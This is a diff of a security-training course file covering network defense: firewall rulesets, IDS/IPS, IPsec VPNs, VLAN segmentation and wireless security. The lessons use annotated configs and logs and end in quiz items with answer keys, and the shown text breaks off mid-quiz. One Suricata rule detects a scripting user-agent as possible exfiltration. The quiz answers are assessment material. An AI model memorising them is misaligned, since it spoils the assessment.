@@ -1,474 +1,470 @@
 /* ===== Level 2 · Core Security ===== */
 "use strict";
 SEC_LEVELS.push({
-  id: "l2", num: 2, name: "Level 2 · Core Security", tag: "Intermediate", color: "#a78bfa",
-  blurb: "The working knowledge of a security analyst: defending networks, hardening web apps, managing identity, knowing the enemy, and running a SOC.",
+  id: "l2", num: 2, name: "Core Security", tag: "Intermediate",
   modules: [
-  /* ---------------- Module 5 ---------------- */
+
+  /* ---------------- netsec ---------------- */
   {
-    id: "netsec", title: "Network Defense", icon: "🧱", tags: "firewall ids ips vpn segmentation vlan wireless wpa3",
-    blurb: "Firewalls, IDS/IPS, VPNs, segmentation and wireless — building the walls.",
+    id: "netsec", title: "Network Defense", code: "DEF",
+    skill: "Read iptables rulesets and Suricata alerts on a perimeter box and decide what is exposed, what is only detected, and what to change first.",
+    blurb: "Rulesets, detection engines, tunnels, segments and wireless — the network layer.",
+    tags: "firewall iptables nftables stateful ids ips suricata vpn ipsec ike esp split tunnel vlan segmentation zero trust wifi wpa2 wpa3 evil twin",
     subs: [
-      {
-        id: "firewalls", title: "Firewalls & Packet Filtering", mins: 7,
-        content: `
-<p>A firewall enforces rules about which traffic may pass. Generations matter:</p>
-<ul>
-<li><strong>Packet filter</strong> (L3/L4): allow/deny by IP, port, protocol. Fast, blind to content. <code>iptables</code>/nftables, AWS Security Groups.</li>
-<li><strong>Stateful</strong>: tracks connection state — allows reply traffic for sessions it saw begin, blocks unsolicited inbound.</li>
-<li><strong>NGFW</strong> (Next-Gen): application awareness (L7), user identity, IPS built in, TLS inspection.</li>
-<li><strong>WAF</strong>: a firewall for HTTP — inspects requests for SQLi/XSS patterns before they hit the app.</li>
-</ul>
-<p>Default posture: <strong>deny by default, allow by exception</strong>. Egress filtering (controlling outbound traffic) is underrated — it bottlenecks malware command-and-control and exfiltration.</p>
-<div class="keypoint">Order matters in rulesets: first match wins. A broad allow above a specific deny silently defeats the deny. Audit rulesets top-down; shadowed rules are a classic audit finding.</div>
-<div class="warstory">Equifax's 2017 breach hinged on an expired certificate that let encrypted traffic flow uninspected for months while attackers exfiltrated 147M records — the inspection appliance was blind, proving 'we have a firewall' and 'we can see what crosses it' are different claims.</div>`,
-        recall: "Packet filter = L3/4 stateless. Stateful = tracks sessions. NGFW = app+user aware. WAF = HTTP firewall. Deny by default; filter egress too; first match wins.",
-        quiz: [
-          { q: "What distinguishes a stateful firewall from a simple packet filter?", o: ["It works at Layer 7", "It tracks connection state, allowing replies to sessions it observed", "It inspects TLS certificates", "It's always cloud-based"], a: 1, why: "Stateful inspection maintains a session table — return traffic for established flows passes automatically; pure packet filters judge each packet alone." },
-          { q: "A WAF differs from a network firewall mainly because it…", o: ["Operates at Layer 2", "Understands HTTP semantics and application-layer attack patterns", "Replaces antivirus", "Filters only outbound traffic"], a: 1, why: "A WAF parses HTTP — parameters, headers, payloads — catching SQLi/XSS that port-based rules can't see." },
-          { q: "Why is egress filtering important?", o: ["It speeds inbound traffic", "It restricts outbound connections, limiting malware C2 and data exfiltration", "It blocks phishing emails", "It replaces NAT"], a: 1, why: "Malware inside your network must talk out; controlling egress breaks C2 beacons and bulk exfil even when a host is compromised." },
-        ],
+
+    {
+      id: "firewalls", title: "Firewalls & packet filtering", mins: 6,
+      intro: `<p>A firewall is a ruleset, and rulesets are read top-down with first-match-wins semantics. The two questions that matter on any box: what's the default policy, and what do the early broad rules shadow?</p>`,
+      artifact: {
+        caption: "iptables -S INPUT",
+        type: "terminal",
+        body: `-P INPUT DROP\n-A INPUT -m state --state ESTABLISHED,RELATED -j ACCEPT\n-A INPUT -p tcp --dport 443 -j ACCEPT\n<span class="hl">-A INPUT -p tcp --dport 22 -s 203.0.113.0/24 -j ACCEPT</span>\n-A INPUT -p tcp --dport 22 -j DROP\n-A INPUT -p tcp --dport 445 -j ACCEPT`,
+        notes: `<p><span class="an">Read</span>Default DROP, established flows allowed, SSH restricted to one management subnet — that's a competent baseline. The last line <strong>accepts SMB/445 from anywhere</strong>, which contradicts the story the first four rules tell and is the audit finding.</p>`,
       },
-      {
-        id: "ids", title: "IDS vs IPS", mins: 6,
-        content: `
-<p>Both look for malicious patterns in traffic:</p>
-<ul>
-<li><strong>IDS</strong> (Intrusion <em>Detection</em> System): passive — a copy of traffic (SPAN/TAP port), raises alerts. Zero risk of breaking traffic; relies on humans to act.</li>
-<li><strong>IPS</strong> (Intrusion <em>Prevention</em> System): inline — sits in the traffic path and can drop/block in real time. Can also accidentally block legitimate business traffic.</li>
-</ul>
-<p>Detection styles: <strong>signature-based</strong> (known patterns — Snort/Suricata rules like <code>alert tcp any any -> $HOME 445 (content:"...";)</code>) misses novel attacks; <strong>anomaly/heuristic-based</strong> (deviations from baseline) catches novel but generates false positives. Practical deployments use both, tuned aggressively.</p>
-<div class="keypoint">Signature tuning is the daily grind: every new rule fires on legit traffic until you whitelist the false positives. An IDS with 500 alerts/day that nobody reads is worth less than a tuned one with 5 alerts/day that everyone reads.</div>
-<div class="warstory">Your own homelab pattern: Suricata in IDS mode on the router, EVE JSON logs into Wazuh — detect first, then selectively enable prevention rules once you trust the tuning. That's exactly how mature SOCs phase in IPS.</div>`,
-        recall: "IDS = passive, alerts (SPAN/TAP). IPS = inline, blocks (risk of breaking business traffic). Signatures = known bad, anomalies = novel but noisy. Tune or drown.",
-        quiz: [
-          { q: "An organization can't tolerate any chance of traffic disruption but wants visibility of attacks. Best choice?", o: ["IPS inline", "IDS passive", "Disable the firewall", "Honeypot"], a: 1, why: "IDS monitors a copy of traffic — zero disruption risk, alerts only. IPS sits inline and can break flows." },
-          { q: "A signature-based IDS struggles most with…", o: ["Known malware patterns", "Zero-day / novel attacks with no signature yet", "Encrypted traffic metadata", "Port scans"], a: 1, why: "Signatures match known patterns; something never seen before has no rule. Anomaly detection complements it for novelty." },
-          { q: "An IPS that keeps blocking a legitimate backup job is exhibiting…", o: ["False positive", "False negative", "True positive", "Honeypot behavior"], a: 0, why: "Flagging benign activity as malicious = false positive. Over-blocking business traffic is the core IPS tuning risk." },
-        ],
+      diagram: { title: "Packet path through a stateful firewall", svg: `<svg viewBox="0 0 720 160" xmlns="http://www.w3.org/2000/svg"><rect x="20" y="50" width="130" height="44" fill="none" stroke="hsl(217 32% 30%)"/><text x="85" y="77" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">packet in</text><line x1="150" y1="72" x2="250" y2="72" stroke="hsl(217 32% 30%)"/><polygon points="250,72 240,67 240,77" fill="hsl(217 32% 30%)"/><rect x="250" y="40" width="200" height="64" fill="none" stroke="hsl(142 76% 36%)"/><text x="350" y="66" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">conntrack table</text><text x="350" y="86" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">ESTABLISHED,RELATED?</text><line x1="450" y1="72" x2="550" y2="72" stroke="hsl(217 32% 30%)"/><polygon points="550,72 540,67 540,77" fill="hsl(217 32% 30%)"/><rect x="550" y="50" width="150" height="44" fill="none" stroke="hsl(217 32% 30%)"/><text x="625" y="77" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">ruleset top-down</text></svg>` },
+      recall: `First match wins — order is policy. Default DROP, allow established/related, restrict management ports to a subnet. An inconsistent allow line is the finding.`,
+      quiz: [
+        { q: "In the artifact ruleset, which line should you flag in an audit and why?", o: ["The ESTABLISHED,RELATED accept — stateful rules are deprecated", "The 445/ANY accept — SMB exposed broadly contradicts the restricted-SSH baseline", "The default DROP policy — default-deny breaks inbound services", "The SSH subnet rule — management ports must be open for break-glass"], a: 1, why: "Everything else is a coherent baseline; 445 open to the internet (or LAN-wide) is the classic wormable exposure (EternalBlue)." },
+        { q: "A new admin appends an SSH-allow for a second subnet at the bottom, after '-A INPUT -p tcp --dport 22 -j DROP'. What happens?", ctx: `-A INPUT -p tcp --dport 22 -s 203.0.113.0/24 -j ACCEPT\n-A INPUT -p tcp --dport 22 -j DROP\n-A INPUT -p tcp --dport 22 -s 198.51.100.0/24 -j ACCEPT   # new`, o: ["Both subnets get SSH — rules are evaluated in parallel", "The new subnet is shadowed — the earlier DROP matches first, so it never applies", "iptables reorders rules by specificity automatically", "The new rule fails to load because DROP terminates the chain"], a: 1, why: "First-match-wins means the blanket DROP above shadows the new allow — the classic ordering mistake." },
+        { q: "You must block C2 beacons from already-compromised hosts. Which firewall change actually helps?", o: ["Tighten inbound port 443 to known CDN ranges", "Add egress filtering limiting outbound destinations and alerting on unusual flows", "Enable SYN cookies on the perimeter", "Switch the default INPUT policy to ACCEPT and filter by process"], a: 1, why: "Beacons are outbound; only egress control touches them. SYN cookies are a flood defense, and netfilter matches flows, not processes." },
+      ],
+    },
+
+    {
+      id: "ids", title: "IDS vs IPS", mins: 6,
+      intro: `<p>An IDS watches a copy of the traffic (SPAN port, tap) and can only alert; an IPS sits inline and can drop. The deployment mode shows up in the alert record itself — the <code>action</code> field tells you whether the engine could do anything at all.</p>`,
+      artifact: {
+        caption: "suricata local.rules + eve.json alert record",
+        type: "log",
+        body: `# /etc/suricata/rules/local.rules\nalert http $HOME_NET any -&gt; $EXTERNAL_NET any (msg:"ET SUSP anomalous user-agent"; flow:established,to_server; http.user_agent; content:"python-requests"; sid:2024512; rev:3;)\n\n# /var/log/suricata/eve.json (one alert, wrapped for reading)\n{"timestamp":"2026-12-24T09:41:22.31Z","event_type":"alert",\n "src_ip":"10.2.4.51","src_port":51882,\n "dest_ip":"203.0.113.9","dest_port":443,"proto":"TCP",\n <span class="hl">"alert":{"action":"allowed","signature_id":2024512,"severity":2}</span>,\n "http":{"http_user_agent":"python-requests/2.28.1","url":"/api/export"}}`,
+        notes: `<p><span class="an">Read</span>The rule fires on a scripting user-agent leaving the network — common for scripted exfiltration, but also for cron jobs calling APIs. <code>action:"allowed"</code> is the tell: the engine <strong>detected and passed</strong> the flow, so this sensor runs in IDS mode, not inline IPS.</p>`,
       },
-      {
-        id: "vpn", title: "VPNs & Tunnels", mins: 6,
-        content: `
-<p>A VPN builds an encrypted tunnel across an untrusted network. Two jobs: <strong>remote-access</strong> (laptop → corporate network) and <strong>site-to-site</strong> (office ↔ office, routers to routers).</p>
-<ul>
-<li><strong>IPsec</strong> — the workhorse: AH (authenticity, no encryption), ESP (encryption+auth), with <em>transport mode</em> (payload only) vs <em>tunnel mode</em> (whole packet — used for site-to-site). IKE handles key exchange.</li>
-<li><strong>TLS VPNs</strong> — browser/client based (OpenVPN, SSL-VPN portals) traverse NAT and firewalls easily.</li>
-<li><strong>WireGuard</strong> — modern, tiny codebase (~4k lines vs OpenVPN's 100k+), fast, modern crypto by default. Great fit for personal/homelab meshes.</li>
-</ul>
-<p><strong>Split tunnel</strong> = only corporate traffic goes through the VPN (fast, but the endpoint's other traffic is exposed); <strong>full tunnel</strong> = everything (safer, slower).</p>
-<div class="keypoint">Modern direction: <strong>ZTNA</strong> (Zero Trust Network Access) replaces 'VPN = access to the whole flat network' with per-application access. A VPN landing you inside the network made one stolen credential catastrophic; ZTNA grants app-by-app.</div>
-<div class="warstory">Hypervisors at a retailer were exposed via a forgotten VPN profile with weak pre-shared keys — attackers went laptop → VPN → flat internal network → payment systems in under 48 hours. Segmentation behind the VPN is as important as the tunnel itself.</div>`,
-        recall: "Remote-access vs site-to-site. IPsec: ESP encrypts, tunnel mode wraps whole packets. WireGuard = modern, small, fast. Split vs full tunnel. ZTNA: per-app instead of flat network.",
-        quiz: [
-          { q: "Which IPsec mode encapsulates the entire original packet (used for site-to-site)?", o: ["Transport mode", "Tunnel mode", "AH mode", "Aggressive mode"], a: 1, why: "Tunnel mode wraps the whole IP packet in a new IP header — standard for gateway-to-gateway links." },
-          { q: "A key security weakness of classic full-network VPN access is…", o: ["Weak encryption standards", "Granting the endpoint broad network access from one credential — flat-network lateral movement", "Slow DNS", "IPv6 only"], a: 1, why: "One phished credential on a flat VPN = the whole internal network. ZTNA restricts to specific applications." },
-          { q: "WireGuard's security advantages over older VPNs include…", o: ["Larger codebase for review", "Minimal codebase and modern mandatory cryptography — smaller attack surface", "Support for WEP", "No key management"], a: 1, why: "~4,000 lines of code and fixed modern cipher choices mean fewer bugs and no weak-algorithm negotiation." },
-        ],
+      diagram: { title: "Where an IPS sits vs an IDS", svg: `<svg viewBox="0 0 720 200" xmlns="http://www.w3.org/2000/svg"><rect x="20" y="30" width="110" height="44" fill="none" stroke="hsl(217 32% 30%)"/><text x="75" y="57" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">internet</text><line x1="130" y1="52" x2="180" y2="52" stroke="hsl(217 32% 30%)"/><circle cx="180" cy="52" r="4" fill="none" stroke="hsl(217 32% 30%)"/><line x1="180" y1="52" x2="230" y2="52" stroke="hsl(217 32% 30%)"/><polygon points="230,52 220,47 220,57" fill="hsl(217 32% 30%)"/><rect x="230" y="30" width="150" height="44" fill="none" stroke="hsl(142 76% 36%)"/><text x="305" y="57" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">IPS (inline)</text><line x1="380" y1="52" x2="440" y2="52" stroke="hsl(217 32% 30%)"/><polygon points="440,52 430,47 430,57" fill="hsl(217 32% 30%)"/><rect x="440" y="30" width="150" height="44" fill="none" stroke="hsl(217 32% 30%)"/><text x="515" y="57" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">protected hosts</text><line x1="180" y1="52" x2="180" y2="140" stroke="hsl(217 32% 30%)"/><line x1="180" y1="140" x2="230" y2="140" stroke="hsl(217 32% 30%)"/><polygon points="230,140 220,135 220,145" fill="hsl(217 32% 30%)"/><rect x="230" y="118" width="150" height="44" fill="none" stroke="hsl(217 32% 30%)"/><text x="305" y="145" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">IDS (span/tap)</text><line x1="380" y1="140" x2="440" y2="140" stroke="hsl(217 32% 30%)"/><polygon points="440,140 430,135 430,145" fill="hsl(217 32% 30%)"/><rect x="440" y="118" width="150" height="44" fill="none" stroke="hsl(217 32% 30%)"/><text x="515" y="145" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">SIEM alerts</text></svg>` },
+      recall: `IDS = copy of the traffic, alert only. IPS = inline, can drop. "action":"allowed" in an alert record means detection without prevention.`,
+      quiz: [
+        { q: "In the artifact's eve.json record, which field tells you the sensor could not have blocked this flow?", o: ["severity — a value of 2 marks the rule as information-only", "action — \"allowed\" means the engine observed the flow and passed it", "flow_id — only flows without a flow_id can be blocked", "signature_id — SIDs above 2000000 are always alert-only"], a: 1, why: "action is the deployment-mode tell: allowed means detect-only. Severity ranks alerts, and SIDs carry no mode semantics." },
+        { q: "You move a sensor from a SPAN port to inline between the core switch and the edge router. What do you gain and what new risk arrives?", o: ["You gain packet capture fidelity but lose visibility into east-west traffic", "You gain the ability to drop packets, but an inline failure can take the link down", "You gain signature updates automatically, but rule tuning becomes impossible", "You gain TLS inspection without deploying certificates"], a: 1, why: "Inline placement is what makes prevention possible — and makes the sensor a single point of failure that needs a bypass or fail-open design." },
+        { q: "Your IDS floods the queue with python-requests alerts, and the source is the legitimate backup server. Best fix?", o: ["Raise the rule severity to 1 so analysts notice it more", "Add a pass rule or threshold exception for the backup host's IP", "Delete the rule — scripting user-agents are never suspicious", "Switch the sensor from IDS to IPS mode to silence duplicates"], a: 1, why: "A targeted pass/threshold keeps detection for every other host. Deleting or severity-thumping trades signal for quiet." },
+      ],
+    },
+
+    {
+      id: "vpn", title: "VPNs & tunnels", mins: 6,
+      intro: `<p>A site-to-site VPN is two gateways that authenticate and build keys (IKE), then encapsulate traffic (ESP). The security question that decides everything else is <strong>what the tunnel can reach</strong> — the traffic selectors, and whether split tunneling routes flows around inspection.</p>`,
+      artifact: {
+        caption: "strongSwan ipsec.conf + ipsec statusall",
+        type: "terminal",
+        body: `# /etc/ipsec.conf — hub to branch\nconn site-to-site\n  left=198.51.100.10\n  leftsubnet=10.10.0.0/16\n  right=203.0.113.10\n  rightsubnet=10.20.0.0/16\n  keyexchange=ikev2\n  esp=aes256gcm16-sha256!\n  auto=start\n\n# ipsec statusall (excerpt)\nsite-to-site[1]: ESTABLISHED 4 minutes ago, 198.51.100.10...203.0.113.10\nsite-to-site[1]: IKEv2: AES_CBC-256/HMAC_SHA2_256_128/PRF_HMAC_SHA2_256\n<span class="hl">site-to-site{2}:  INSTALLED, TUNNEL, ESP in/out SPIs: c4a19e02/7d31b8af\nsite-to-site{2}:  10.10.0.0/16 === 10.20.0.0/16</span>`,
+        notes: `<p><span class="an">Read</span>Phase 1 (IKE SA) is up, phase 2 (CHILD SA) installed with matching traffic selectors <code>10.10.0.0/16 === 10.20.0.0/16</code>. Anything outside those selectors <strong>never enters the tunnel</strong> — the most common site-to-site failure is a missing subnet in exactly this line.</p>`,
       },
-      {
-        id: "segmentation", title: "Segmentation, VLANs & Zero Trust Basics", mins: 7,
-        content: `
-<p>Flat networks are attacker heaven: compromise one host, reach everything. <strong>Segmentation</strong> carves the network into zones with controlled crossings:</p>
-<ul>
-<li><strong>VLANs</strong> (L2 separation on switches) + <strong>ACLs / firewall rules</strong> (L3 policy) between them.</li>
-<li><strong>DMZ</strong>: internet-facing servers live in their own zone; internal network never directly touches the internet.</li>
-<li><strong>Microsegmentation</strong>: policies down to individual workload pairs (East-West traffic), typically enforced in the hypervisor or by a service mesh.</li>
-</ul>
-<p>Classic rules: servers reach databases, but users don't; IoT cameras talk to their NVR, nothing else; guest Wi-Fi can reach the internet only. <strong>East-West traffic</strong> (lateral, internal) historically got almost no inspection — attackers live there. That gap is exactly what the <strong>Zero Trust</strong> model attacks: <em>never trust, always verify</em> — every request authenticated and authorized regardless of network location.</p>
-<div class="keypoint">Zero Trust pillars: strong identity (MFA everywhere), least-privilege authorization per request, assume breach, verify explicitly (device health, location, risk). It's an architecture and mindset, not a product you buy.</div>
-<div class="warstory">The 2013 Target breach: attackers entered via an HVAC vendor's remote-access account, then pivoted across a flat network to point-of-sale systems. Segmented POS VLANs with strict East-West rules would have quarantined the pivot.</div>`,
-        recall: "Flat = attacker heaven. VLAN+ACL zones, DMZ for internet-facing, microsegment East-West. Zero trust: never trust always verify, MFA, least privilege, assume breach.",
-        quiz: [
-          { q: "Web servers that must be reachable from the internet should live…", o: ["On the internal LAN", "In a DMZ segment", "On the domain controller", "In the management VLAN"], a: 1, why: "The DMZ isolates internet-exposed systems so a compromise there doesn't directly touch internal resources." },
-          { q: "'East-West' traffic refers to…", o: ["Internet-bound traffic", "Traffic between systems inside the network (lateral movement)", "VPN traffic", "DNS queries"], a: 1, why: "North-South = in/out of the datacenter; East-West = lateral internal flows — the path of post-exploitation." },
-          { q: "Which best captures the Zero Trust principle?", o: ["Trust the internal network, verify the internet", "Never trust, always verify — authenticate and authorize every request regardless of origin", "Use only hardware firewalls", "Encrypt all databases"], a: 1, why: "Location grants nothing; identity, device health and context do, on every single request." },
-        ],
+      recall: `IKE authenticates and builds keys; CHILD SAs carry the traffic, scoped by the selectors on the INSTALLED line. Split tunneling decides which flows bypass corporate inspection.`,
+      quiz: [
+        { q: "Branch users reach the file server at 10.20.5.30 through the VPN, but nothing in 10.21.0.0/16 responds. What does the artifact show?", o: ["Phase 1 uses AES-CBC, which the branch gateway rejects", "10.21.0.0/16 falls outside the installed selector 10.20.0.0/16, so it never enters the tunnel", "The ESP SPI c4a19e02 expired and needs a rekey", "auto=start only installs one CHILD SA per daemon"], a: 1, why: "The statusall line is the ground truth: only 10.20.0.0/16 is covered. Add the subnet to rightsubnet and rekey." },
+        { q: "Remote users connect with split tunneling — corporate subnets only, everything else out their local link. What is the actual risk?", o: ["IKE phase 2 rekeys twice as often on split tunnels", "Traffic to non-corporate destinations bypasses corporate egress controls and monitoring", "ESP packets become visible to home-router firewalls", "Client certificates must be reissued for each split route"], a: 1, why: "Split tunneling trades convenience for loss of visibility and control over the client's other traffic — a policy decision, not a bug." },
+        { q: "An auditor asks what IKE phase 1 and phase 2 each accomplish on your gateway. Correct answer:", o: ["Phase 1 encrypts user data; phase 2 authenticates the gateways", "Phase 1 authenticates the gateways and builds the secure control channel; phase 2 negotiates the CHILD SAs that carry traffic", "Phase 1 negotiates ESP SPIs; phase 2 validates certificates", "Phase 1 handles IPv4 selectors; phase 2 handles IPv6"], a: 1, why: "IKE SA (phase 1) is the authenticated control channel; the CHILD SAs negotiated inside it carry the actual data." },
+      ],
+    },
+
+    {
+      id: "segmentation", title: "Segmentation, VLANs & zero trust basics", mins: 7,
+      intro: `<p>VLANs split a switch into broadcast domains; the security value appears only when an L3 firewall restricts traffic <em>between</em> them. Zero trust generalizes the idea: no flow is trusted because of where it came from — every flow is authenticated and authorized.</p>`,
+      artifact: {
+        caption: "sw1# show vlan brief + inter-VLAN policy",
+        type: "terminal",
+        body: `sw1# show vlan brief\nVLAN  Name        Status    Ports\n10    corp        active    Gi1/0/1-24\n20    iot         active    Gi1/0/25-40\n<span class="hl">30    guest       active    Gi1/0/41-46</span>\n99    mgmt        active    Gi1/0/47-48\n\n# L3 firewall inter-VLAN policy (excerpt)\npermit ip 10.1.10.0/24 10.1.99.0/24      # corp -&gt; mgmt\npermit udp 10.1.20.0/24 10.1.10.53/32 53 # iot -&gt; corp DNS only\n<span class="err">permit ip 10.1.30.0/24 10.1.10.0/24     # guest -&gt; corp: any port, any host</span>`,
+        notes: `<p><span class="an">Read</span>The VLANs exist, but the policy between them barely does: guests reach <strong>every corp host on every port</strong>. Segmentation is a policy claim, not a switch feature — the permit line is where it is tested.</p>`,
       },
-      {
-        id: "wireless", title: "Wireless Security", mins: 6,
-        content: `
-<p>Wi-Fi security generations:</p>
-<ul>
-<li><strong>WEP</strong> — dead. Broken IV reuse; crackable in minutes.</li>
-<li><strong>WPA</strong> — stopgap (TKIP), also deprecated.</li>
-<li><strong>WPA2</strong> — AES-CCMP, the decade standard. Its weakness: the <strong>4-way handshake</strong> can be captured and cracked offline if the PSK is weak — and KRACK (2017) exploited handshake reinstallation.</li>
-<li><strong>WPA3</strong> — current standard: <strong>SAE</strong> (Dragonfly) replaces the PSK handshake, giving <em>forward secrecy</em> and resistance to offline dictionary attacks; <strong>192-bit mode</strong> for enterprise; protected management frames.</li>
-</ul>
-<p>Enterprise vs personal: <strong>WPA2/WPA3-Personal (PSK)</strong> — everyone shares one password; leave the company, reset the network. <strong>WPA2/WPA3-Enterprise (802.1X)</strong> — each user authenticates individually via a RADIUS server with EAP; per-user revocation, per-user logging. 802.1X also does wired NAC (Network Access Control).</p>
-<div class="keypoint">Other wireless domains: Bluetooth (pairing attacks, BlueBorne), RFID/NFC badge cloning, and rogue/evil-twin APs. Defense basics: WPA3-Enterprise, hidden ≠ secure, certificate validation on clients (protects against evil twins), and monitoring for rogue APs.</div>
-<div class="warstory">Evil-twin attacks at airports: a hotspot named 'Airport_Free_WiFi' harvests credentials from captive portals. Devices with 802.1X certificate validation refuse the impostor — that's why enterprise Wi-Fi beats PSK beyond password sharing.</div>`,
-        recall: "WEP dead → WPA2 (AES-CCMP, crackable PSK offline) → WPA3 (SAE, forward secrecy, offline-attack resistant). Enterprise = 802.1X + RADIUS, per-user auth. Validate certs vs evil twins.",
-        quiz: [
-          { q: "WPA3's key improvement over WPA2-Personal is…", o: ["Faster speeds", "SAE handshake resisting offline password guessing with forward secrecy", "Longer passwords allowed", "5 GHz only"], a: 1, why: "WPA2's 4-way handshake permits offline dictionary attacks on captured traffic; WPA3-SAE requires interaction per guess." },
-          { q: "WPA2-Enterprise differs from Personal primarily by…", o: ["Using WEP", "Authenticating each user via 802.1X against a RADIUS server", "Disabling encryption", "Only working on wired networks"], a: 1, why: "802.1X/EAP + RADIUS gives per-user credentials, revocation and audit — instead of one shared PSK." },
-          { q: "An 'evil twin' attack works by…", o: ["Cloning a user's MAC", "Deploying a rogue AP imitating a legitimate SSID to capture traffic/logins", "Cracking WPA3", "Flooding DHCP"], a: 1, why: "Clients auto-join the stronger imitated SSID; certificate-validating enterprise setups detect the impostor." },
-        ],
+      diagram: { title: "Inter-VLAN traffic must traverse the L3 firewall", svg: `<svg viewBox="0 0 720 220" xmlns="http://www.w3.org/2000/svg"><rect x="20" y="20" width="150" height="40" fill="none" stroke="hsl(217 32% 30%)"/><text x="95" y="45" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">VLAN10 corp</text><rect x="20" y="90" width="150" height="40" fill="none" stroke="hsl(217 32% 30%)"/><text x="95" y="115" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">VLAN20 iot</text><rect x="20" y="160" width="150" height="40" fill="none" stroke="hsl(217 32% 30%)"/><text x="95" y="185" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">VLAN30 guest</text><line x1="170" y1="40" x2="300" y2="85" stroke="hsl(217 32% 30%)"/><polygon points="300,85 289,84 294,77" fill="hsl(217 32% 30%)"/><line x1="170" y1="110" x2="300" y2="100" stroke="hsl(217 32% 30%)"/><polygon points="300,100 290,96 290,105" fill="hsl(217 32% 30%)"/><line x1="170" y1="180" x2="300" y2="115" stroke="hsl(217 32% 30%)"/><polygon points="300,115 290,119 295,124" fill="hsl(217 32% 30%)"/><rect x="300" y="70" width="170" height="60" fill="none" stroke="hsl(142 76% 36%)"/><text x="385" y="95" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">inter-VLAN firewall</text><text x="385" y="115" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">policy per flow</text><line x1="470" y1="100" x2="540" y2="100" stroke="hsl(217 32% 30%)"/><polygon points="540,100 530,95 530,105" fill="hsl(217 32% 30%)"/><rect x="540" y="70" width="160" height="60" fill="none" stroke="hsl(217 32% 30%)"/><text x="620" y="95" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">mgmt / servers</text><text x="620" y="115" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">DNS, apps, DC</text></svg>` },
+      recall: `VLANs separate; the L3 firewall policy decides. Zero trust: authorize every flow by identity and need, never by network location alone.`,
+      quiz: [
+        { q: "Which line in the artifact most undermines the segmentation story?", o: ["The corp -&gt; mgmt permit — management VLANs must never be reachable", "The guest -&gt; corp permit ip any — guests get unrestricted reach into every corp host", "The iot DNS-only rule — UDP 53 cannot carry exfiltration", "VLAN 99 existing — management VLANs are deprecated practice"], a: 1, why: "The other two permits are scoped (DNS-only, or admin-to-mgmt); the guest rule is any/any and defeats the segment boundary." },
+        { q: "A flat 10.1.0.0/16 office network: ransomware on one workstation reaches file servers over SMB within minutes. Which change most slows lateral movement?", o: ["Upgrade switch firmware to the latest LTS release", "Put servers in their own zone and allow SMB only from workstation subnets that need it", "Move the backbone to 10 Gbps with jumbo frames enabled", "Disable IPv6 and LLDP on all client workstations"], a: 1, why: "Lateral movement rides on broad reachability; a server zone with scoped SMB rules removes the flat path. Throughput and protocol tweaks change nothing about reachability." },
+        { q: "Management asks what 'zero trust' changes about your guest-to-corp rule. Answer:", o: ["Remove the firewall and rely on endpoint agents only", "Treat guest devices as untrusted regardless of VLAN — authenticate each session and authorize per application", "Encrypt all inter-VLAN traffic with IPsec so location stops mattering", "Collapse VLANs into one flat IPv6 network and microsegment later"], a: 1, why: "Zero trust replaces location-based trust with per-session authentication and least-privilege authorization — the any/any permit becomes per-app grants." },
+      ],
+    },
+
+    {
+      id: "wireless", title: "Wireless security", mins: 6,
+      intro: `<p>WPA2-PSK puts every user's security in one shared passphrase; WPA2/WPA3-Enterprise (802.1X/EAP) authenticates each user against RADIUS. WPA3 adds SAE, which resists offline dictionary attacks against captured handshakes. The other wireless risk is impersonation: a rogue AP that borrows your SSID.</p>`,
+      artifact: {
+        caption: "hostapd.conf + wpa_cli scan_results",
+        type: "terminal",
+        body: `# hostapd.conf (lobby AP)\nssid=CORP-GUEST\nwpa=2\nwpa_key_mgmt=WPA-PSK\nrsn_pairwise=CCMP\nwpa_passphrase=welcome2026!\n\n# wpa_cli scan_results (corp laptop, lobby)\nbssid / freq / sig / flags / ssid\naa:bb:cc:00:11:22  5180  -42  <span class="hl">[WPA2-EAP-CCMP][ESS]</span>    CORP-SECURE\naa:bb:cc:00:11:23  2412  -67  [WPA2-PSK-CCMP][ESS]   CORP-GUEST\n9e:44:11:02:ab:71  2412  -55  [WPA2-PSK-CCMP][ESS]   CORP-GUEST  <span class="err"># other bssid, same channel</span>`,
+        notes: `<p><span class="an">Read</span>CORP-SECURE uses EAP — per-user credentials against RADIUS, the right design for staff. The third entry is suspicious: <strong>same SSID, different BSSID, stronger signal, same channel</strong> as the lobby AP — the shape of an evil twin waiting for auto-connect clients.</p>`,
       },
+      recall: `Enterprise (802.1X/EAP) gives per-user identity; PSK is one shared secret for everyone. WPA3-SAE fixes the offline-guessing weakness of PSK handshakes. Verify BSSIDs before trusting a familiar SSID.`,
+      quiz: [
+        { q: "Which evidence in the scan makes an evil-twin AP plausible?", o: ["CORP-SECURE runs EAP with CCMP encryption", "A second CORP-GUEST BSSID on channel 1 with a stronger signal than the known lobby AP", "The lobby passphrase welcome2026! is dictionary-weak", "A -67 dBm signal level indicates packet loss"], a: 1, why: "Same SSID, unknown BSSID, same channel, stronger signal — clients may auto-roam to it. Passphrase weakness and signal level are unrelated to impersonation." },
